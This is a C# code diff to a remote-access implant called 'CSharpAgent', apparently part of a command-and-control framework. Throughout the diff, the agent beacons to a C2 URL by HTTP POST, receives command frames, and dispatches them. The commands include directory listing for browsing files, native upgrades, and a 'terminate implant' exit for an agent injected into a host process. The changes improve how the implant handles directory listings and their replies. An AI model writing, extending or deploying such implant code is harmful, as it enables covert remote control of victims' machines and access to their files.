@@ -81,57 +81,66 @@ namespace CSharpAgent
             var pending = new List<byte[]> { Reply(0, 0) }; // [status:u32][corrId:u32] - the owed reply
             var post = 0;
 
-            while (true)
+            try
             {
-                post++;
-                // [6] only on the FIRST POST - healthy idle iterations stay silent (a line
-                // per 20-30 s long-poll would grow the file forever).
-                if (post == 1)
-                    Logger.Info("[6] POST #1 - sending {0} bytes, the owed first beacon rides this one", BuildFrames(pending).Length);
+                while (true)
+                {
+                    post++;
+                    // [6] only on the FIRST POST - healthy idle iterations stay silent (a line
+                    // per 20-30 s long-poll would grow the file forever).
+                    if (post == 1)
+                        Logger.Info("[6] POST #1 - sending {0} bytes, the owed first beacon rides this one", BuildFrames(pending).Length);
 
-                byte[] responseBody;
-#if DEBUG
-                try { responseBody = Post(beaconUrl, headers, BuildFrames(pending)); }
-                catch (Exception ex)
-                {
-                    Logger.Error("[exit] POST #{0} threw - {1} | no inner chain, died before any bytes hit the wire = request SETUP (a header value - see [5]); " +
-                        "SecureChannelFailure = the TLS mask/schannel brick", post, Diag.Describe(ex));
-                    Log("beacon failed - stopping");
-                    return;
-                }
-#else
-                try { responseBody = Post(beaconUrl, headers, BuildFrames(pending)); }
-                catch (Exception) { responseBody = null; }
-#endif
-                if (responseBody == null)
-                {
-                    Logger.Error("[exit] POST #{0} not 200 - answer was not a clean 200, fatal per the beacon contract (no retry loop)", post);
-                    Logger.Error("[exit] beacon failed - stopping");
-                    return;
-                }
-                if (post == 1)
-                    Logger.Info("[7] POST #1 ok - got {0} bytes back, transport established" +
-                        (responseBody.Length == 0 ? "; empty body = nothing queued, entering the silent beacon loop" : ""), responseBody.Length);
+                    byte[] responseBody;
+    #if DEBUG
+                    try { responseBody = Post(beaconUrl, headers, BuildFrames(pending)); }
+                    catch (Exception ex)
+                    {
+                        Logger.Error("[exit] POST #{0} threw - {1} | no inner chain, died before any bytes hit the wire = request SETUP (a header value - see [5]); " +
+                            "SecureChannelFailure = the TLS mask/schannel brick", post, Diag.Describe(ex));
+                        Log("beacon failed - stopping");
+                        return;
+                    }
+    #else
+                    try { responseBody = Post(beaconUrl, headers, BuildFrames(pending)); }
+                    catch (Exception) { responseBody = null; }
+    #endif
+                    if (responseBody == null)
+                    {
+                        Logger.Error("[exit] POST #{0} not 200 - answer was not a clean 200, fatal per the beacon contract (no retry loop)", post);
+                        Logger.Error("[exit] beacon failed - stopping");
+                        return;
+                    }
+                    if (post == 1)
+                        Logger.Info("[7] POST #1 ok - got {0} bytes back, transport established" +
+                            (responseBody.Length == 0 ? "; empty body = nothing queued, entering the silent beacon loop" : ""), responseBody.Length);
 
 
-                pending.Clear();
-                var frames = ParseFrames(responseBody);
-                if (frames == null)
-                {
-                    Logger.Error("[exit] malformed - response body is not a valid [u32le len][bytes] frame stream, fatal");
-                    return; // malformed body - fatal, same as a bad status
+                    pending.Clear();
+                    var frames = ParseFrames(responseBody);
+                    if (frames == null)
+                    {
+                        Logger.Error("[exit] malformed - response body is not a valid [u32le len][bytes] frame stream, fatal");
+                        return; // malformed body - fatal, same as a bad status
+                    }
+                    if (frames.Count == 0) continue;
+                    foreach (var command in frames)
+                    {
+    #if DEBUG
+                        Logger.Info("[cmd] 0x{0:X2} - command frame, {1} bytes, corrId {2}",
+                            command.Length > 0 ? command[0] : (byte)0, command.Length,
+                            command.Length >= 5 ? BitConverter.ToUInt32(command, 1) : 0);
+    #endif
+                        var reply = Dispatch(command);
+                        if (reply != null) pending.Add(reply); // Exit never returns from Dispatch
+                    }
                 }
-                if (frames.Count == 0) continue;
-                foreach (var command in frames)
-                {
-#if DEBUG
-                    Logger.Info("[cmd] 0x{0:X2} - command frame, {1} bytes, corrId {2}",
-                        command.Length > 0 ? command[0] : (byte)0, command.Length,
-                        command.Length >= 5 ? BitConverter.ToUInt32(command, 1) : 0);
-#endif
-                    var reply = Dispatch(command);
-                    if (reply != null) pending.Add(reply); // Exit never returns from Dispatch
-                }
+            }
+            finally
+            {
+                // Every listing the loop opened dies with it: a directory handle left behind
+                // would keep a removable volume from ejecting.
+                ListingCursors.Default.CloseAll();
             }
         }
 
@@ -178,10 +187,10 @@ namespace CSharpAgent
         // Command dispatch. Commands arrive as [opcode][corrId:u32le][payload...] - the id is
         // echoed in every reply after the status: [status:u32][corrId:u32] (id 0 = unmatched).
         // Exit (0x0A) never returns - it kills the host process (and any
-        // agent injected into it: correct "terminate implant" semantics). UpgradeNative (0x0C)
-        // is this breed's ONE capability; everything else - the deserialization UpgradeNetFramework
-        // included - replies status 2 (unknown for this breed), mirroring how the JScript
-        // agent treats every command but its own.
+        // agent injected into it: correct "terminate implant" semantics). The file commands
+        // (0x05-0x07) and UpgradeNative (0x0C) are its categories; everything else - the
+        // deserialization UpgradeNetFramework included - replies status 2 (unknown for this
+        // breed), mirroring how the JScript agent treats every command but its own.
         private static byte[] Dispatch(byte[] command)
         {
             var corrId = command.Length >= 5 ? BitConverter.ToUInt32(command, 1) : 0;
@@ -251,8 +260,12 @@ namespace CSharpAgent
                     byte[] body;
                     if(command[0] == 5)
                     {
-                        var path = FileSystemCommands.DecodePath(command, 5);
-                        body = path == null ? null : FileSystemCommands.GetDirectoryContent(path);
+                        // ListDirectory answers for itself, in the C2's own shapes: a whole
+                        // directory or one page of a larger one, a refusal with its cause
+                        // ([status 1][cause u32]), or the bare status word that acknowledges a
+                        // CLOSE - so it carries the reply's status.
+                        byte[] listingBody;
+                        return ReplyWithBody(FileSystemCommands.ListDirectory(command, out listingBody), corrId, listingBody);
                     }
                     else
                     {
